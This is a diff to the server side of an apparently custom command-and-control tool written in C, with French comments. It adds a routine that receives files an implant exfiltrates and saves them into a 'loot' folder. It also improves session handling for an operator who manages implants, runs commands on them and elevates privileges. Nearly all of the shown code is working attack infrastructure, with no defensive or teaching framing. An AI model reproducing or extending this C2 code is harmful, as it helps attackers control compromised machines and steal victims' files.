@@ -46,8 +46,11 @@
 #include <string.h>
 #include <unistd.h>
 #include <pthread.h>
+#include <sys/stat.h>
+#include <time.h>
+#include <errno.h>
 
-#define BUFFER_SIZE   4096     /* taille max d'une réponse de l'implant   */
+#define BUFFER_SIZE   65536    /* taille max d'une réponse de l'implant   */
 #define MAX_CMD_LEN   1024     /* taille max d'une commande opérateur     */
 #define MAX_SESSIONS  32       /* nombre max de sessions simultanées      */
 
@@ -66,6 +69,7 @@ static int             g_session_count = 0;
 static pthread_mutex_t g_lock = PTHREAD_MUTEX_INITIALIZER;
 
 static int g_listener_fd = -1; /* fd du socket d'écoute TCP              */
+static volatile int g_current_sid = -1; /* -1 = menu, >= 0 = dans interact(sid) */
 
 /*
  * add_session — Enregistre une nouvelle connexion dans le tableau global.
@@ -109,12 +113,88 @@ static void *accept_thread(void *arg) {
             tls_close(c);
             continue;
         }
-        /* Notification dans le terminal (peut interrompre l'affichage du prompt) */
+        /* Notification dans le terminal — réaffiche le bon prompt */
         printf("\n[+] Nouvelle session #%d (%s)\n", id, tls_version(c));
-        printf("[C2]> ");
+        int sid = g_current_sid;
+        if (sid >= 0)
+            printf("[S%d]> ", sid);
+        else
+            printf("[C2]> ");
         fflush(stdout);
     }
     return NULL;
+}
+
+/* ========================= Réception de fichier ========================= */
+
+/*
+ * receive_file — Reçoit un fichier binaire envoyé par l'implant (protocole FILE:).
+ *
+ * L'implant envoie : "FILE:<nom>:<taille>\n" + octets bruts + "\x00END".
+ * Cette fonction parse le header (déjà reçu dans `hdr`), reçoit les octets
+ * via TLS, et sauvegarde dans loot/<timestamp>_<nom>.
+ *
+ * Retourne 1 si le fichier a été sauvegardé, 0 sinon.
+ */
+static int receive_file(tls_conn *conn, const char *hdr, int hdr_len,
+                        char *buf, int buf_sz) {
+    char filename[256];
+    long file_size;
+    char loot_path[512];
+    FILE *fp;
+    long received;
+    int n;
+    time_t now;
+    struct tm *tm;
+    char ts[32];
+
+    if (sscanf(hdr, "FILE:%255[^:]:%ld", filename, &file_size) != 2 ||
+        file_size <= 0 || file_size > 16 * 1024 * 1024) {
+        fprintf(stderr, "[C2] Header FILE invalide\n");
+        return 0;
+    }
+
+    mkdir("loot", 0755);
+
+    now = time(NULL);
+    tm = localtime(&now);
+    strftime(ts, sizeof(ts), "%Y%m%d_%H%M%S", tm);
+    snprintf(loot_path, sizeof(loot_path), "loot/%s_%s", ts, filename);
+
+    fp = fopen(loot_path, "wb");
+    if (fp == NULL) {
+        fprintf(stderr, "[C2] Impossible de créer %s : %s\n",
+                loot_path, strerror(errno));
+        return 0;
+    }
+
+    printf("[*] Réception de %s (%ld octets)…\n", filename, file_size);
+    fflush(stdout);
+
+    received = 0;
+    while (received < file_size) {
+        int want = (file_size - received > buf_sz) ? buf_sz
+                                                   : (int)(file_size - received);
+        n = tls_recv(conn, buf, want);
+        if (n <= 0)
+            break;
+        fwrite(buf, 1, (size_t)n, fp);
+        received += n;
+    }
+    fclose(fp);
+
+    if (received == file_size) {
+        printf("[+] Fichier sauvegardé : %s (%ld octets)\n", loot_path, received);
+    } else {
+        fprintf(stderr, "[!] Réception incomplète : %ld/%ld octets\n",
+                received, file_size);
+    }
+
+    /* Consomme le marqueur \x00END final */
+    n = tls_recv(conn, buf, buf_sz);
+    (void)n;
+
+    return (received == file_size);
 }
 
 /* ========================= Shell interactif ========================= */
@@ -140,6 +220,7 @@ static void interact(session_t *s) {
     char buf[BUFFER_SIZE];
     int  n;
 
+    g_current_sid = s->id;
     printf("[*] Session #%d — %s\n", s->id, s->info);
     printf("[*] 'elevate' = admin | 'bg' = menu | 'close' = fermer session | 'exit' = quitter implant\n\n");
 
@@ -250,26 +331,37 @@ static void interact(session_t *s) {
 
         /* Réception de la sortie de la commande.
          * L'implant envoie la sortie suivie de "\x00END" (marqueur de fin).
-         * On boucle tant qu'on n'a pas reçu le marqueur. */
-        while ((n = tls_recv(s->conn, buf, sizeof(buf) - 1)) > 0) {
-            buf[n] = '\0';
-            fputs(buf, stdout);
-            fflush(stdout);
-
-            /* Détecte le marqueur de fin "\x00END" (4 derniers octets) */
-            if (n >= 4 && memcmp(buf + n - 4, "\x00END", 4) == 0)
-                break;
-            /* Réponse courte : tout reçu en un seul SSL_read */
-            if (n < (int)sizeof(buf) - 1)
-                break;
-        }
+         * Si la réponse commence par "FILE:", c'est un transfert binaire. */
+        n = tls_recv(s->conn, buf, sizeof(buf) - 1);
         if (n <= 0) {
             fprintf(stderr, "[C2] Implant #%d déconnecté\n", s->id);
             s->alive = 0;
             break;
         }
+        buf[n] = '\0';
+
+        if (n >= 5 && memcmp(buf, "FILE:", 5) == 0) {
+            receive_file(s->conn, buf, n, buf, sizeof(buf));
+        } else {
+            fputs(buf, stdout);
+            fflush(stdout);
+
+            if (!(n >= 4 && memcmp(buf + n - 4, "\x00END", 4) == 0) &&
+                n >= (int)sizeof(buf) - 1) {
+                while ((n = tls_recv(s->conn, buf, sizeof(buf) - 1)) > 0) {
+                    buf[n] = '\0';
+                    fputs(buf, stdout);
+                    fflush(stdout);
+                    if (n >= 4 && memcmp(buf + n - 4, "\x00END", 4) == 0)
+                        break;
+                    if (n < (int)sizeof(buf) - 1)
+                        break;
+                }
+            }
+        }
         printf("\n");
     }
+    g_current_sid = -1;
 }
 
 /* ========================= Point d'entrée ========================= */
